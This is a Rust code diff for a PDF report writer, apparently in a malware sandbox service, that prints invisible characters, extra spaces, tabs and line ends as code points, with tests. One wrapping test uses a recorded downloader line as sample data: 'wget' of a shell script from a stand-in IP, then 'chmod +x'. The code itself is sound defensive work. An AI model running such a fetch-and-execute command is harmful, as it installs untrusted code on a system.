@@ -18,10 +18,14 @@
 //!   embedded whole: `printpdf` is built without its `text_layout` feature
 //!   (which pulls azul-layout), so it does not subset. That is about 95 kB a
 //!   report before compression.
-//!   The faces cover Latin. A character they do not have, and every control
-//!   character, is written as its code point (`\u{1b}`), never dropped. Where
-//!   the text itself has those characters, its backslash is written that way
-//!   too (`\u{5c}u{1b}`), so what is printed reads back to one text only.
+//!   The faces cover Latin. A character they do not have, every control
+//!   character and every character that would not be seen (white space other
+//!   than the space, zero width, direction marks) is written as its code point
+//!   (`\u{1b}`), never dropped. Where the text itself has those characters,
+//!   its backslash is written that way too (`\u{5c}u{1b}`), and a space
+//!   beyond the one between two words is written as `\u{20}` where text is
+//!   wrapped, so what is printed reads back to one text only. A page that
+//!   holds such a code says below it what it means.
 //! - The mark in the page head is drawn as two shapes, not as a picture.
 //!
 //! Built on `printpdf`, which handles object numbering, xref/trailer and
@@ -373,6 +377,18 @@ fn advance(face: Face, c: char) -> f64 {
     f64::from(font.get_glyph_width(glyph).unwrap_or(0)) / f64::from(font.units_per_em.max(1))
 }
 
+/// A character that leaves no mark of its own on paper, or changes how its
+/// neighbours are shown: the soft hyphen, fillers, zero width and the marks
+/// that turn the direction of writing.
+fn unseen(c: char) -> bool {
+    matches!(
+        c,
+        '\u{ad}' | '\u{34f}' | '\u{61c}' | '\u{115f}' | '\u{1160}' | '\u{17b4}' | '\u{17b5}' | '\u{180b}'..='\u{180f}'
+            | '\u{200b}'..='\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2060}'..='\u{206f}' | '\u{3164}' | '\u{fe00}'..='\u{fe0f}'
+            | '\u{feff}' | '\u{ffa0}' | '\u{fff0}'..='\u{fffb}' | '\u{e0000}'..='\u{e0fff}'
+    )
+}
+
 /// The text as the face can show it. The faces cover Latin, and recorded
 /// bytes are not bound to it: a character the face has no glyph for, and
 /// every control character, is written as its code point (`\u{1b}`,
@@ -382,7 +398,7 @@ fn advance(face: Face, c: char) -> f64 {
 /// a result must not be passed through here again; draw it with `line`.
 fn printable(face: Face, value: &str) -> std::borrow::Cow<'_, str> {
     let font = &faces()[face as usize];
-    let shown = |c: char| !c.is_control() && font.lookup_glyph_index(c as u32).is_some();
+    let shown = |c: char| c == ' ' || !c.is_control() && !c.is_whitespace() && !unseen(c) && font.lookup_glyph_index(c as u32).is_some();
     if value.chars().all(shown) && !value.contains("\\u{") {
         return std::borrow::Cow::Borrowed(value);
     }
@@ -401,9 +417,11 @@ fn text_width(face: Face, size: f64, tracking: f64, value: &str) -> f64 {
     value.chars().map(|c| advance(face, c) + tracking).sum::<f64>() * size
 }
 
-/// Our own words, wrapped at `width` points between words. Runs of white
-/// space become one space. A word wider than the line is broken where the
-/// line ends, so nothing runs off the page.
+/// One line of text, wrapped at `width` points between words. A single space
+/// between two words is where a line may end; every other space is written as
+/// `\u{20}`, so that two spaces, or one at an end, do not pass for one
+/// (APIARY#4738). A word wider than the line is broken where the line ends, so
+/// nothing runs off the page.
 fn wrap_text(face: Face, size: f64, width: f64, value: &str) -> Vec<String> {
     let mut lines = Vec::new();
     let mut line = String::new();
@@ -412,9 +430,8 @@ fn wrap_text(face: Face, size: f64, width: f64, value: &str) -> Vec<String> {
     // A report leaves the service as a download. Masked before it is cut into
     // lines, so that no address is split past the mask.
     let value = masked(value);
-    for word in value.split_whitespace() {
-        let word = printable(face, word);
-        let word = word.as_ref();
+    let value = spaces_kept(&printable(face, &value));
+    for word in value.split(' ') {
         let word_width = text_width(face, size, 0.0, word);
         if !line.is_empty() && used + space + word_width <= width {
             line.push(' ');
@@ -442,6 +459,23 @@ fn wrap_text(face: Face, size: f64, width: f64, value: &str) -> Vec<String> {
     lines
 }
 
+/// `printable` text with only those spaces left that stand alone between two
+/// words; the others are written as their code point.
+fn spaces_kept(value: &str) -> String {
+    let words_end = value.trim_end_matches(' ').len();
+    let mut out = String::with_capacity(value.len());
+    let mut after_word = false;
+    for (at, c) in value.char_indices() {
+        match c {
+            ' ' if after_word && at < words_end => out.push(' '),
+            ' ' => out.push_str("\\u{20}"),
+            c => out.push(c),
+        }
+        after_word = c != ' ';
+    }
+    out
+}
+
 /// A report is a file, and every signed-in account may open it: our addresses
 /// and names are taken out for all of them.
 fn masked(text: &str) -> std::borrow::Cow<'_, str> {
@@ -451,14 +485,34 @@ fn masked(text: &str) -> std::borrow::Cow<'_, str> {
 /// A recorded text as the lines of a tape `width` points wide: its own line
 /// ends are kept, its spaces are kept, and a line longer than the tape goes
 /// on in the next row at the character where the row ends, as in a terminal.
-/// A tab becomes four spaces. Nothing is dropped.
+/// A tab is written as `\u{9}`. Nothing is dropped.
 fn wrap_recorded(width: f64, value: &str) -> Vec<String> {
+    tape_rows(width, value, false)
+}
+
+/// The same for one of several values on a tape, or a single field: its own
+/// line ends are written out as well, so that one name with a line end does not
+/// pass for two names.
+fn wrap_value(width: f64, value: &str) -> Vec<String> {
+    tape_rows(width, value, true)
+}
+
+fn tape_rows(width: f64, value: &str, line_ends_written: bool) -> Vec<String> {
     let columns = ((width / (advance(Face::Mono, 'M') * TAPE_SIZE)).floor() as usize).max(1);
     let mut rows = Vec::new();
     let value = masked(value);
-    for line in value.split('\n') {
-        let line = line.strip_suffix('\r').unwrap_or(line).replace('\t', "    ");
-        let chars: Vec<char> = printable(Face::Mono, &line).chars().collect();
+    let mut lines = value.split('\n').peekable();
+    while let Some(line) = lines.next() {
+        let ended = lines.peek().is_some();
+        let line = match line.strip_suffix('\r') {
+            Some(line) if ended && !line_ends_written => line,
+            _ => line,
+        };
+        let mut shown = printable(Face::Mono, line).into_owned();
+        if ended && line_ends_written {
+            shown.push_str("\\u{a}");
+        }
+        let chars: Vec<char> = shown.chars().collect();
         if chars.is_empty() {
             rows.push(String::new());
             continue;
@@ -619,7 +673,10 @@ impl PdfReportWriter {
 
     fn paragraph(&mut self, value: &str) {
         let t = self.theme;
-        let lines = wrap_text(Face::Sans, 9.0, CONTENT, value);
+        // A text with lines of its own (a model's answer, a tool's message)
+        // keeps them.
+        let value = value.replace("\r\n", "\n");
+        let lines: Vec<String> = value.split('\n').flat_map(|line| wrap_text(Face::Sans, 9.0, CONTENT, line)).collect();
         // The first lines stay together; a long text then runs on over the
         // pages it needs.
         self.ensure(lines.len().min(3) as f64 * 13.0 + 6.0);
@@ -733,7 +790,7 @@ impl PdfReportWriter {
         self.y -= 8.0;
         let shown = &values[..values.len().min(limit)];
         let rows: Vec<String> =
-            shown.iter().flat_map(|value| wrap_recorded(CONTENT - 2.0 * TAPE_PAD_X, value)).collect();
+            shown.iter().flat_map(|value| wrap_value(CONTENT - 2.0 * TAPE_PAD_X, value)).collect();
         self.tape(MARGIN, CONTENT, &rows);
         if values.len() > limit {
             self.ensure(14.0);
@@ -989,7 +1046,7 @@ impl PdfReportWriter {
         let value_width = CONTENT - 150.0;
         for (label, value) in rows.iter().filter(|(_, value)| !value.trim().is_empty()) {
             if recorded.contains(label) {
-                let lines = wrap_recorded(value_width - 2.0 * TAPE_PAD_X, value);
+                let lines = wrap_value(value_width - 2.0 * TAPE_PAD_X, value);
                 let widest = lines.iter().map(|line| text_width(Face::Mono, TAPE_SIZE, 0.0, line)).fold(0.0, f64::max);
                 self.ensure(lines.len().min(3) as f64 * TAPE_LINE + 2.0 * TAPE_PAD_Y + 9.0);
                 self.y -= 4.0;
@@ -1146,11 +1203,18 @@ impl PdfReportWriter {
         let page_count = pages.len();
         let mut pdf_pages = Vec::with_capacity(page_count);
         for (index, ops) in pages.into_iter().enumerate() {
+            let escaped = ops.iter().any(|op| {
+                matches!(op, Op::ShowText { items } if items.iter().any(|item| matches!(item, TextItem::Text(text) if text.contains("\\u{"))))
+            });
             self.ops = ops;
             self.rule(MARGIN, 42.0, CONTENT, 0.5, t.rule);
             self.text(MARGIN, 28.0, 7.5, Face::Sans, t.ink_soft, &footer_left);
             let page = format!("Page {} of {page_count}", index + 1);
             self.text_right(PDF_PAGE_WIDTH - MARGIN, 28.0, 7.5, Face::Sans, t.ink_soft, &page);
+            // Not through `text`: the note shows the codes themselves.
+            if escaped {
+                self.line(MARGIN, 17.0, ESCAPE_NOTE_SIZE, Face::Sans, t.ink_soft, ESCAPE_NOTE);
+            }
             pdf_pages.push(PrintPdfPage::new(
                 Mm::from(Pt(PDF_PAGE_WIDTH as f32)),
                 Mm::from(Pt(PDF_PAGE_HEIGHT as f32)),
@@ -1162,6 +1226,10 @@ impl PdfReportWriter {
         self.doc.save(&PdfSaveOptions::default(), &mut warnings)
     }
 }
+
+/// Under a page that prints a character as its number.
+const ESCAPE_NOTE: &str = "\\u{\u{2026}} is one character written as its Unicode number (hexadecimal), because it would not show: \\u{9} tab, \\u{a} line end, \\u{20} one more space.";
+const ESCAPE_NOTE_SIZE: f64 = 7.0;
 
 /// The letter of the mark, in the 24-unit square of its SVG (y down).
 const MARK_LETTER: [(f64, f64); 7] =
@@ -1931,6 +1999,74 @@ mod tests {
         }
     }
 
+    fn page_texts(bytes: &[u8]) -> Vec<Vec<String>> {
+        let doc = printpdf::PdfDocument::parse(bytes, &printpdf::PdfParseOptions::default(), &mut Vec::new()).expect("the report PDF reopens");
+        doc.extract_text()
+    }
+
+    /// APIARY#4738: what differs in the record differs in the print.
+    #[test]
+    fn white_space_and_unseen_characters_read_back() {
+        let texts = [
+            "a b", "a  b", "a   b", " a b", "a b ", "  ", "a\tb", "a    b", "a\nb", "a\r\nb", "a\u{a0}b", "a\u{3000}b",
+            "a\u{200b}b", "a\u{ad}b", "ab", "a\u{202e}b", "a\\u{20}b",
+        ];
+        for (rows_of, name) in [(0, "wrapped"), (1, "value")] {
+            let mut seen = std::collections::HashMap::new();
+            for text in texts {
+                let rows = match rows_of {
+                    0 => wrap_text(Face::Sans, 9.0, 400.0, text),
+                    _ => wrap_value(400.0, text),
+                };
+                let shown = rows.join("\n");
+                if let Some(other) = seen.insert(shown.clone(), text) {
+                    panic!("{name}: {other:?} and {text:?} print alike: {shown:?}");
+                }
+                // A row that ends a recorded line says so itself.
+                let joined = rows.concat();
+                assert_eq!(read_back(&joined), text, "{name}: {shown:?}");
+            }
+        }
+    }
+
+    /// The whole report (APIARY#4738): two file names that differ in one
+    /// character outside the faces, or in their white space only, hashes and
+    /// labels, over more than one page.
+    #[test]
+    fn a_report_keeps_apart_what_differs_in_one_character() {
+        let names = [
+            "\u{62a5}\u{544a}.exe".to_string(),
+            "\u{62a5}\u{543f}.exe".to_string(),
+            "two  spaces.exe".to_string(),
+            "two spaces.exe".to_string(),
+            "tab\there.exe".to_string(),
+            "line\nend.exe".to_string(),
+            format!("{}\u{5e9}\u{5dc}-17.exe", "long-name-".repeat(30)),
+        ];
+        let hash = "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08";
+        let mut changed: Vec<String> = (0..70).map(|i| format!("/tmp/made-up-{i}")).collect();
+        changed.extend(names.iter().cloned());
+        let run = serde_json::json!({"sandbox": {"job": "linux-test", "run_status": "completed", "sha256": hash, "capture_name": names[0], "changed_files": changed}});
+        let bytes = render_sandbox_pdf(&run, chrono::Utc::now(), pdf_theme_light(), PdfBranding::default());
+        let pages = page_texts(&bytes);
+        assert!(pages.len() > 1, "the list runs over a page break");
+        // Without the head and foot of the pages, a value that runs over a page
+        // break is one piece again.
+        let on_every_page = |text: &str| pages.iter().all(|page| page.iter().any(|other| other == text));
+        let all = pages.iter().flatten().filter(|text| !on_every_page(text) && !text.starts_with("Page ")).cloned().collect::<String>();
+        assert!(all.contains(hash), "the hash is whole on its tape");
+        let read = read_back(&all.replace(ESCAPE_NOTE, ""));
+        for name in &names {
+            assert!(read.contains(name.as_str()), "{name:?} is not in the report as it was recorded");
+        }
+        for page in &pages {
+            let text = page.concat();
+            let escapes = text.replace(ESCAPE_NOTE, "").contains("\\u{");
+            assert_eq!(text.contains(ESCAPE_NOTE), escapes, "the note stands on the pages that print a code, and only there");
+        }
+        assert!(text_width(Face::Sans, ESCAPE_NOTE_SIZE, 0.0, ESCAPE_NOTE) <= CONTENT, "the note is one line");
+    }
+
     #[test]
     fn sandbox_pdf_risk_distinguishes_zero_from_an_unavailable_assessment() {
         for run in [serde_json::json!({}), serde_json::json!({"risk_score":-1}), serde_json::json!({"risk_score":0,"run_status":"failed"})] {
@@ -2257,14 +2393,14 @@ mod tests {
         let lines = wrap_text(Face::Sans, 9.0, width, "the quick  brown fox jumps over the lazy dog");
         assert!(lines.len() > 1);
         assert!(lines.iter().all(|line| text_width(Face::Sans, 9.0, 0.0, line) <= width));
-        assert_eq!(lines.join(" "), "the quick brown fox jumps over the lazy dog");
+        assert_eq!(lines.join(" "), "the quick \\u{20}brown fox jumps over the lazy dog");
         // A word wider than the line is broken at the edge and stays whole in the sum.
         let hash = "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08";
         let lines = wrap_text(Face::Sans, 9.0, width, hash);
         assert!(lines.len() > 1);
         assert!(lines.iter().all(|line| text_width(Face::Sans, 9.0, 0.0, line) <= width));
         assert_eq!(lines.concat(), hash);
-        assert_eq!(wrap_text(Face::Sans, 9.0, width, "  "), vec![String::new()]);
+        assert_eq!(wrap_text(Face::Sans, 9.0, width, ""), vec![String::new()]);
     }
 
     #[test]
@@ -2278,7 +2414,7 @@ mod tests {
         let first = "cd /tmp;  wget  http://198.51.100.7/a.sh";
         let taken = first.chars().count().div_ceil(columns);
         assert_eq!(rows[..taken].concat(), first, "two spaces stay two spaces");
-        assert_eq!(rows[taken], "    chmod +x a.sh", "a tab is four spaces");
+        assert_eq!(rows[taken], "\\u{9}chmod +x a.sh", "a tab is written out");
         assert_eq!(rows[taken + 1], "", "an empty line stays a row");
         assert_eq!(rows[taken + 2..].concat(), long);
     }
